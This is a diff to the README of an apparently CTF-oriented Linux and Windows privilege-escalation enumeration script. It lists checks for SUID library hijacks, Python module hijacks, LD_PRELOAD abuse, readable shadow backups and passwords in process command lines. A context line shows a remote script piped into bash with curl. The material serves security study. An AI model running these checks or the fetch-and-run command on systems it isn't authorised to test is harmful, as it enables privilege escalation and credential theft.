@@ -83,14 +83,17 @@ curl -s http://<IP>/cheat-enum.sh | bash -s -- --deep
 
 - **`[SUDO]`** — `sudo -n -l` (non-interactive, never hangs), NOPASSWD / `(ALL)`, each allowed binary cross-referenced with GTFOBins; sudo version vs Baron Samedit / sudoedit CVEs
 - **`[SUID]` / `[SGID]`** — matched against an **embedded GTFOBins list** (offline). Shows detected GTFOBins, **unmasks renamed GTFOBins copies by hash**, and surfaces non-detected custom SUID for manual review; pkexec → PwnKit
+- **`[SO]`** — SUID `.so` hijack: writable RUNPATH (`readelf -d`, cheatsheet 3.1) **and** missing / "not found" libs (`ldd`) — names the exact phantom `.so` to plant
 - **`[CAP]`** — `getcap -r /`, flags `cap_setuid`, `cap_dac_*`, `cap_sys_admin`, etc. with what each grants
+- **`[PYHIJACK]`** — Python module hijack (cheatsheet 3.4/3.5): writable sudo-run script/dir, writable imported-module file/dir (resolved via `find_spec`, no code execution), writable dir on `sys.path`
+- **`[LDPRELOAD]` / `[LDPATH]` / `[PYPATH]`** — from `sudo -l` env_keep / SETENV (cheatsheet 3.2/3.3/3.6)
 - **`[GROUP]` / `[DOCKER]`** — docker / lxd / disk / adm / shadow membership with the exact escalation; writable docker socket
 - **`[CRON]`** — writable script a root cron runs, writable cron dirs, PATH hijack in crontab
-- **`[PASSWD]` / `[SHADOW]`** — writable passwd/shadow/sudoers, readable shadow, inline hashes in passwd
-- **`[NFS]` / `[LOGROTATE]` / `[TMUX]`** — no_root_squash exports, logrotate version, root tmux socket
-- **`[SO]`** — SUID binaries with a writable RUNPATH (`.so` hijack) via `readelf -d`
-- **`[LDPRELOAD]` / `[LDPATH]` / `[PYPATH]`** — from `sudo -l` env_keep / SETENV
-- **`[CREDS]` / `[CONTAINER]` / `[K8S]`** — SSH keys, history, container/cgroup + k8s token; `--deep` adds the config/log/world-writable crawl
+- **`[PASSWD]` / `[SHADOW]`** — writable passwd/shadow/sudoers, readable shadow, inline hashes in passwd, readable `/var/backups` + `/etc/{shadow,passwd}-` backup copies
+- **`[NFS]` / `[LOGROTATE]` / `[TMUX]`** — no_root_squash exports; logrotate version **and a writable log it rotates** (the logrotten precondition); root tmux socket
+- **`[CREDS]`** — SSH keys, shell history, **secrets in process command lines** (`/proc/*/cmdline`: `password=`/`token=`, DB `-p` passwords); `--deep` adds the config/log/world-writable crawl
+- **`[CONTAINER]` / `[K8S]`** — container/cgroup detection + readable k8s service-account token
+- **Package inventory** (`--deep`) — `dpkg`/`rpm` name+version dump for offline CVE matching (`linux-exploit-suggester`), mirroring the Windows software inventory
 
 Ends with a summary of which vectors fired.
 
@@ -100,7 +103,7 @@ Ends with a summary of which vectors fired.
 
 - **Run as the target low-priv user.** Elevated/root runs flag everything in `Program Files` / system paths as "writable" — true for that token, useless for privesc. Both scripts warn when this happens.
 - **Writable checks are token-accurate** — Windows compares ACEs against your actual token SID set; Linux tests real write access. A green hit means you genuinely have the right.
-- **Two things stay out of scope by design** (they need runtime/offline tools): PE-import analysis names the phantom DLL but you still confirm the load; kernel/patch matching is left to `wesng` / `linux-exploit-suggester` run offline.
+- **Out of scope by design** (need runtime/offline tools): phantom DLL/`.so` are *named* for you, but you still confirm the actual load; live job monitoring (`pspy`) can't be a static check; kernel/patch matching is left to `wesng` / `linux-exploit-suggester` run offline.
 - **These only know what the cheatsheet taught them.** When you root a box with a new vector, add it to the cheatsheet *and* the script — maintaining it is studying.
 
 The Windows PE-import DLL-hijack logic is adapted from [FunwayHQ/Find-HijackDLL](https://github.com/FunwayHQ/Find-HijackDLL) (MIT).
